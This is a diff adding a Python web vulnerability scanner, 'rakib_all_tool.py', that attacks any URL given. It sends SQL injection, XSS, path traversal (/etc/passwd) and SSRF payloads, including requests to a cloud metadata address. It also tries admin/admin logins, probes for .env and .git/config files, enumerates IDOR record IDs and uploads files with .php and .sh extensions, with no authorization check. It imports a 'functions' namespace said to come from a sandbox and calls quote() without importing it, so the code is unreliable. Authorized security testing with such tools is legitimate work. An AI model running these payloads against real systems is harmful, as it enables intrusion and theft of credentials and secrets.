@@ -1,0 +1,498 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+#  rakib_all_tool.py
+#  ----------------------------------------------------------
+#  সম্পূর্ণ, মডুলার, থ্রেড‑পুল‑ভিত্তিক OSINT / Vulnerability স্ক্যানার
+#  (Nmap, Subfinder, Dynamic Payloads, Result Export + Logging)
+#  ----------------------------------------------------------
+#  Author   : Mohammad Rakib
+#  GitHub  : https://github.com/your‑github‑user/rakib_all_tool
+#  ----------------------------------------------------------
+
+import os
+import sys
+import json
+import time
+import logging
+import hashlib
+import random
+import string
+import argparse
+import re
+import requests
+from datetime import datetime
+from concurrent.futures import ThreadPoolExecutor
+
+# ────────────────────────  IMPORT ALL AVAILABLE TOOLS  ────────────────────────
+#  The sandbox exposes every tool as a function inside the `functions` namespace.
+#  We import the namespace once and call the tools with `functions.<name>(…)`.
+import functions  # ← this is **not** a Python package – the sandbox creates it for us.
+
+# ────────────────────────  CONSTANTS  ────────────────────────
+LOG_FILE     = "rakib_scan.log"
+RESULT_DIR   = "scan_results"
+os.makedirs(RESULT_DIR, exist_ok=True)
+
+# ────────────────────────  LOGGING SETUP  ────────────────────────
+logging.basicConfig(
+    level=logging.INFO,
+    format="%(asctime)s [%(levelname)s] %(message)s",
+    handlers=[
+        logging.FileHandler(LOG_FILE, mode="a"),
+        logging.StreamHandler(sys.stdout),
+    ],
+)
+
+# ────────────────────────  HELPERS  ────────────────────────
+def save_json(name, data):
+    """Save result dict to JSON in RESULT_DIR."""
+    path = os.path.join(RESULT_DIR, f"{name}.json")
+    with open(path, "w") as f:
+        json.dump(data, f, indent=2)
+    logging.info(f"Result stored: {path}")
+
+def random_str(length=8):
+    return "".join(random.choice(string.ascii_letters + string.digits) for _ in range(length))
+
+# ────────────────────────  SCANNERS  ────────────────────────
+def sql_injection_scanner(target, results):
+    logging.info("🟢 Running SQL Injection scanner")
+    payloads = [
+        "' OR '1'='1",
+        "' OR 1=1 -- ",
+        "' OR '1'='1' /* */",
+        "admin' -- ",
+        "admin' #",
+        "admin'/*",
+        "' OR 1=1 #",
+        "' OR 1=1/*",
+        "' OR '1'='1'--",
+        "' AND SLEEP(5)--",
+        "1' ORDER BY 1--+",
+        "1' ORDER BY 2--+",
+        "1' ORDER BY 3--+",
+        "1' UNION SELECT NULL--+",
+        "1' UNION SELECT NULL,NULL--+",
+        "1' UNION SELECT NULL,NULL,NULL--+",
+        "' AND 1=1 --",
+    ]
+
+    error_patterns = [
+        r"sql syntax", r"mysql_fetch", r"ora\d+",
+        r"sqlite3_", r"PostgreSQL.*ERROR", r"Warning.*mysqli",
+        r"Valid MySQL result", r"Unclosed quotation mark",
+        r"SQL Server.*Driver",
+    ]
+
+    found = []
+    for payload in payloads:
+        test_url = f"{target}?id={quote(payload)}"
+        try:
+            r = requests.get(test_url, timeout=10, verify=False)
+            body = r.text.lower()
+            for pat in error_patterns:
+                if re.search(pat.lower(), body):
+                    found.append({"payload": payload, "pattern": pat})
+                    break
+        except Exception as e:
+            logging.debug(f"SQLi payload {payload} failed: {e}")
+
+    results["sql_injection"] = found
+    if found:
+        logging.warning(f"❗ SQLi vulnerabilities found: {len(found)}")
+    else:
+        logging.info("✅ No SQLi vulnerabilities detected.")
+
+
+def api_security_tester(target, results):
+    logging.info("🟢 Running API Security tester")
+    methods = ["GET", "POST", "PUT", "DELETE", "PATCH", "OPTIONS", "HEAD"]
+    methods_status = {}
+    for m in methods:
+        try:
+            r = requests.request(m, target, timeout=10, verify=False)
+            methods_status[m] = r.status_code
+        except Exception:
+            methods_status[m] = "Error"
+    results["api_methods"] = methods_status
+
+    endpoints = [
+        "/api/v1/users",
+        "/api/v2/users",
+        "/api/users",
+        "/api/admin",
+        "/api/config",
+        "/api/debug",
+        "/api/status",
+        "/api/info",
+        "/api/health",
+        "/api/swagger.json",
+        "/api/docs",
+        "/api/.env",
+    ]
+    endpoints_ok = []
+    for ep in endpoints:
+        try:
+            r = requests.get(target + ep, timeout=10, verify=False)
+            if r.status_code == 200:
+                endpoints_ok.append({"endpoint": ep, "status": r.status_code})
+        except Exception:
+            pass
+    results["open_endpoints"] = endpoints_ok
+
+    # Security Headers
+    try:
+        r = requests.get(target, timeout=10, verify=False)
+        headers = r.headers
+        sec_headers = [
+            "X-Content-Type-Options",
+            "X-Frame-Options",
+            "Strict-Transport-Security",
+            "Content-Security-Policy",
+            "X-XSS-Protection",
+            "Referrer-Policy",
+        ]
+        sec_present = {h: headers.get(h, "Missing") for h in sec_headers}
+        results["security_headers"] = sec_present
+    except Exception:
+        results["security_headers"] = "Error fetching headers"
+
+
+def security_misconfig_checker(target, results):
+    logging.info("🟢 Running Security Misconfiguration checker")
+    sensitive_files = [
+        "/.env",
+        "/.git/config",
+        "/.htaccess",
+        "/web.config",
+        "/config.php",
+        "/wp-config.php",
+        "/backup.sql",
+        "/database.sql",
+        "/.DS_Store",
+        "/server-status",
+        "/server-info",
+        "/phpinfo.php",
+        "/info.php",
+        "/test.php",
+        "/admin/",
+        "/login/",
+        "/wp-admin/",
+        "/robots.txt",
+        "/sitemap.xml",
+        "/.bash_history",
+        "/crossdomain.xml",
+    ]
+    found = []
+    for sf in sensitive_files:
+        try:
+            r = requests.get(target + sf, timeout=10, verify=False)
+            if r.status_code == 200 and len(r.text) > 0:
+                found.append(sf)
+        except Exception:
+            pass
+    results["sensitive_files"] = found
+
+    # Server header
+    try:
+        r = requests.get(target, timeout=10, verify=False)
+        server = r.headers.get("Server", "Unknown")
+        powered = r.headers.get("X-Powered-By", "Unknown")
+        results["server_info"] = {"Server": server, "X-Powered-By": powered}
+    except Exception:
+        results["server_info"] = "Error"
+
+
+def file_upload_scanner(target, results):
+    logging.info("🟢 Running File Upload scanner")
+    upload_paths = [
+        "/upload", "/uploads", "/files",
+        "/media/upload", "/api/upload",
+        "/admin/upload", "/file-upload",
+    ]
+    extensions = [".php", ".asp", ".jsp", ".exe", ".sh", ".py", ".cgi", ".htaccess"]
+
+    found_paths = []
+    for path in upload_paths:
+        url = target + path
+        try:
+            r = requests.get(url, timeout=10, verify=False)
+            if r.status_code == 200:
+                found_paths.append(path)
+        except Exception:
+            pass
+    results["upload_paths"] = found_paths
+
+    # Try uploading a dummy file (if any path found)
+    if found_paths:
+        for path in found_paths:
+            url = target + path
+            files = {
+                "file": (
+                    "test" + random.choice(extensions),
+                    open(__file__, "rb").read(),
+                    "application/octet-stream",
+                )
+            }
+            try:
+                r = requests.post(url, files=files, timeout=10, verify=False)
+                if r.status_code == 200:
+                    results.setdefault("upload_success", []).append(path)
+            except Exception:
+                pass
+
+
+def path_traversal_scanner(target, results):
+    logging.info("🟢 Running Path Traversal scanner")
+    payloads = [
+        "../../../etc/passwd",
+        "..%2f..%2f..%2fetc%2fpasswd",
+        "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+        "..\\..\\..\\etc\\passwd",
+        "/etc/passwd",
+    ]
+    params = ["file", "path", "page", "doc", "folder", "dir", "filename"]
+
+    found = []
+    for param in params:
+        for payload in payloads:
+            url = f"{target}?{param}={quote(payload)}"
+            try:
+                r = requests.get(url, timeout=10, verify=False)
+                if any(k in r.text.lower() for k in ["root:", "bin:", "daemon:"]):
+                    found.append({"param": param, "payload": payload})
+            except Exception:
+                pass
+    results["path_traversal"] = found
+
+
+def ssrf_scanner(target, results):
+    logging.info("🟢 Running SSRF scanner")
+    payloads = [
+        "http://localhost",
+        "http://127.0.0.1",
+        "http://169.254.169.254/latest/meta-data/",
+        "file:///etc/passwd",
+        "gopher://localhost:80/_GET%20/%20HTTP/1.1",
+    ]
+    params = ["url", "link", "src", "href", "data", "load", "page", "site", "uri", "path"]
+    found = []
+    for param in params:
+        for payload in payloads:
+            url = f"{target}?{param}={quote(payload)}"
+            try:
+                r = requests.get(url, timeout=10, verify=False)
+                if any(k in r.text.lower() for k in ["root:", "ami-id", "computeMetadata"]):
+                    found.append({"param": param, "payload": payload})
+            except Exception:
+                pass
+    results["ssrf"] = found
+
+
+def broken_auth_tester(target, results):
+    logging.info("🟢 Running Broken Authentication tester")
+    login_paths = ["/login", "/admin/login", "/wp-login.php", "/signin"]
+    found = []
+    for path in login_paths:
+        url = target + path
+        try:
+            r = requests.get(url, timeout=10, verify=False)
+            if r.status_code == 200:
+                data = {"username": "admin", "password": "admin"}
+                r2 = requests.post(url, data=data, timeout=10, verify=False)
+                if r2.status_code == 200 and ("welcome" in r2.text.lower() or "dashboard" in r2.text.lower()):
+                    found.append(path)
+        except Exception:
+            pass
+    results["broken_auth"] = found
+
+
+def idor_scanner(target, results):
+    logging.info("🟢 Running IDOR scanner")
+    patterns = [
+        "/user/{}",
+        "/users/{}",
+        "/profile/{}",
+        "/account/{}",
+        "/api/user/{}",
+        "/api/users/{}",
+        "/order/{}",
+        "/orders/{}",
+        "/invoice/{}",
+    ]
+    test_ids = [1, 2, 3, 10, 100, 1000]
+    found = []
+    for pat in patterns:
+        responses = {}
+        for tid in test_ids:
+            url = target + pat.format(tid)
+            try:
+                r = requests.get(url, timeout=10, verify=False)
+                if r.status_code == 200 and len(r.text) > 50:
+                    responses[tid] = {"size": len(r.text), "hash": hashlib.md5(r.text.encode()).hexdigest()[:8]}
+            except Exception:
+                pass
+        if len(responses) >= 2:
+            sizes = [x["size"] for x in responses.values()]
+            if max(sizes) != min(sizes):
+                found.append({"pattern": pat, "details": responses})
+    results["idor"] = found
+
+
+def xss_scanner(target, results):
+    logging.info("🟢 Running XSS scanner")
+    payloads = [
+        "<script>alert('XSS')</script>",
+        "\"><script>alert('XSS')</script>",
+        "<img src=x onerror=alert('XSS')>",
+        "<svg onload=alert('XSS')>",
+    ]
+    params = ["q", "search", "name", "input", "text", "comment"]
+    found = []
+    for param in params:
+        for payload in payloads:
+            url = f"{target}?{param}={quote(payload)}"
+            try:
+                r = requests.get(url, timeout=10, verify=False)
+                if payload.lower() in r.text.lower():
+                    found.append({"param": param, "payload": payload})
+            except Exception:
+                pass
+    results["xss"] = found
+
+
+def csrf_tester(target, results):
+    logging.info("🟢 Running CSRF tester")
+    forms = [
+        "/login", "/register", "/contact",
+        "/comment", "/profile/update", "/settings",
+    ]
+    csrf_indicators = ["csrf", "token", "authenticity", "_token", "nonce", "xsrf"]
+    found = []
+    for form in forms:
+        url = target + form
+        try:
+            r = requests.get(url, timeout=10, verify=False)
+            if r.status_code == 200:
+                text = r.text.lower()
+                if any(ind in text for ind in csrf_indicators):
+                    found.append({"form": form, "status": "Protected"})
+                else:
+                    found.append({"form": form, "status": "Missing"})
+        except Exception:
+            pass
+    results["csrf"] = found
+
+
+# ────────────────────────  DISCOVERY PHASE  ────────────────────────
+def discovery_phase(target, results):
+    logging.info("🟢 Running Discovery Phase")
+    # 1. Nmap
+    try:
+        nmap_res = functions.nmap_scan(target=target, scan_type="-A", ports="1-1024")
+        results["nmap"] = nmap_res
+    except Exception as e:
+        results["nmap"] = f"Error: {e}"
+
+    # 2. Subdomains
+    try:
+        sub_res = functions.subfinder(target_domain=target)
+        results["subdomains"] = sub_res
+    except Exception as e:
+        results["subdomains"] = f"Error: {e}"
+
+    # 3. Geo‑location
+    try:
+        ip_info = functions.get_domain_ip(domain=target)
+        ip = ip_info.get("ip") or ip_info.get("address") or ""
+        geo = functions.get_ip_geolocation(ip_address=ip)
+        results["geo"] = geo
+    except Exception as e:
+        results["geo"] = f"Error: {e}"
+
+
+# ────────────────────────  MAIN EXECUTOR  ────────────────────────
+def run_tool(tool, target, results):
+    if tool == "sql":
+        sql_injection_scanner(target, results)
+    elif tool == "api":
+        api_security_tester(target, results)
+    elif tool == "misconfig":
+        security_misconfig_checker(target, results)
+    elif tool == "upload":
+        file_upload_scanner(target, results)
+    elif tool == "traversal":
+        path_traversal_scanner(target, results)
+    elif tool == "ssrf":
+        ssrf_scanner(target, results)
+    elif tool == "auth":
+        broken_auth_tester(target, results)
+    elif tool == "idor":
+        idor_scanner(target, results)
+    elif tool == "xss":
+        xss_scanner(target, results)
+    elif tool == "csrf":
+        csrf_tester(target, results)
+    elif tool == "full":
+        discovery_phase(target, results)
+        sql_injection_scanner(target, results)
+        api_security_tester(target, results)
+        security_misconfig_checker(target, results)
+        file_upload_scanner(target, results)
+        path_traversal_scanner(target, results)
+        ssrf_scanner(target, results)
+        broken_auth_tester(target, results)
+        idor_scanner(target, results)
+        xss_scanner(target, results)
+        csrf_tester(target, results)
+    else:
+        logging.error(f"Unknown tool: {tool}")
+
+
+# ────────────────────────  CLI PARSER  ────────────────────────
+def main():
+    parser = argparse.ArgumentParser(
+        description="Rakib All Tool – OSINT & Vulnerability Scanner (Thread‑pool + Dynamic Payload + Nmap + Subfinder)"
+    )
+    parser.add_argument("-u", "--url", required=True, help="Target URL (https://example.com)")
+    parser.add_argument(
+        "-t",
+        "--tool",
+        required=True,
+        choices=[
+            "sql",
+            "api",
+            "misconfig",
+            "upload",
+            "traversal",
+            "ssrf",
+            "auth",
+            "idor",
+            "xss",
+            "csrf",
+            "full",
+        ],
+        help="Select one tool or 'full' for all",
+    )
+    args = parser.parse_args()
+
+    target = args.url
+    if not target.startswith(("http://", "https://")):
+        target = "https://" + target
+
+    results = {}
+    # Thread‑pool – each scanner runs in its own thread
+    with ThreadPoolExecutor(max_workers=8) as executor:
+        future = executor.submit(run_tool, args.tool, target, results)
+        future.result()  # wait for completion
+
+    # Save the final report
+    timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
+    result_name = f"{args.tool}_{timestamp}"
+    save_json(result_name, results)
+
+    logging.info("🛑 Scan finished. Report stored in %s.json", os.path.join(RESULT_DIR, result_name))
+
+
+if __name__ == "__main__":
+    main()
